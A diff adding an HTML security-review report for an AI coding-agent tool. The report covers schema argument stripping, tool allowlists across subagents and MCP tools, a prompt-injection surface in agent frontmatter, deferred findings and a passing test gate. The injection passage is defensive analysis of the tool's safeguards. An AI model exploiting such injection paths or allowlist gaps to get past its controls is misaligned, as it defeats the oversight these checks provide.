+<li><strong><code>z.object</code> strips unknown keys</strong>, so an <code>additionalProperties</code> passthrough
+does not smuggle extra arguments; the permissive <code>z.record</code> fallback only
+applies to schemas with no usable <code>properties</code>, and those arguments go to the
+server that published the schema.</li>
+<li><strong>Flush re-entrancy is sound.</strong> <code>onPrompt</code> re-enters from its own <code>finally</code>,
+but <code>running</code> is set synchronously before the async body, so the re-entry runs
+exactly one queued prompt and each nesting level returns immediately — no
+concurrent runs, no stack growth.</li>
+<li><strong>Tool allowlists filter every entry point.</strong> <code>filterToolsByAllowlist</code> runs on
+the list handed to the loop, and a subagent inherits the parent&#39;s already
+filtered list minus <code>task</code>, so a named agent&#39;s allowlist survives nesting.
+There is no &quot;inside&quot; path — bash subshells are bash (filtered as a unit), and
+MCP tools are ordinary <code>Tool</code> entries filtered by id like any other.</li>
+<li><strong>Prompt injection through agent frontmatter</strong> is user-controlled by design,
+as the brief states. Worth recording that the body is the only free-text field
+that reaches the prompt; <code>mode</code>, <code>model</code> and <code>tools</code> are all validated against
+fixed vocabularies, and <code>mode</code> is now clamped (finding 19).</li>
+</ul>
+<h2>Left undone, and why</h2>
+<ul>
+<li><strong>Finding 24 has no automated test.</strong> <code>onPrompt</code> is a closure inside
+<code>index.ts</code>&#39;s interactive path, and <code>index.ts</code> calls <code>main()</code> at module scope —
+importing it from a test would launch the CLI. Testing it needs either an
+<code>import.meta.main</code> guard on the entrypoint or extracting the turn-runner into
+its own module. Both change coordinator-owned startup semantics, which is not
+a call to make inside a review round, so the fix is structural (everything
+inside <code>try</code>/<code>finally</code>) and verified by inspection. Recommend the
+<code>import.meta.main</code> guard as a follow-up — it is one line and makes the whole
+host testable.</li>
+<li><strong>Finding 29 (reconnect cooldown) not implemented.</strong> It is a behavioural
+change to connection lifecycle rather than a security fix, and this round
+already reshaped <code>src/mcp/</code> substantially; stacking more behaviour change on a
+module its author may still be iterating on is the wrong trade.</li>
+<li><strong>Two <code>tests/mcp.test.ts</code> cases were updated, not weakened.</strong> They asserted
+that a <em>project</em>-defined server auto-starts and that a parsed server has no
+<code>source</code> field — both encode the behaviour finding 20 removes. The eager-start
+case now exercises the global layer (which still starts eagerly, so the
+original intent is still covered) and a new case asserts the project server is
+listed, warned about, not spawned, and still connectable on demand.</li>
+</ul>
+<h2>Round 2 test gate</h2>
+<p><code>bun run typecheck</code> — clean.</p>
+<p>Full suite: <strong>863 pass / 0 fail</strong> across 37 files — green, including the two
+<code>tui-regions</code> pinning tests that were failing at the start of this round and
+were fixed by another agent&#39;s concurrent work.</p>
+<p>No new dependencies. No commits, no pushes.</p>
+
+    </article>
+  </div>
+  <footer>Haxo is free software under the MIT license. <a href="https://github.com/Haxford/Haxo-Agent">Source on GitHub</a>.</footer>
+</body>
+</html>
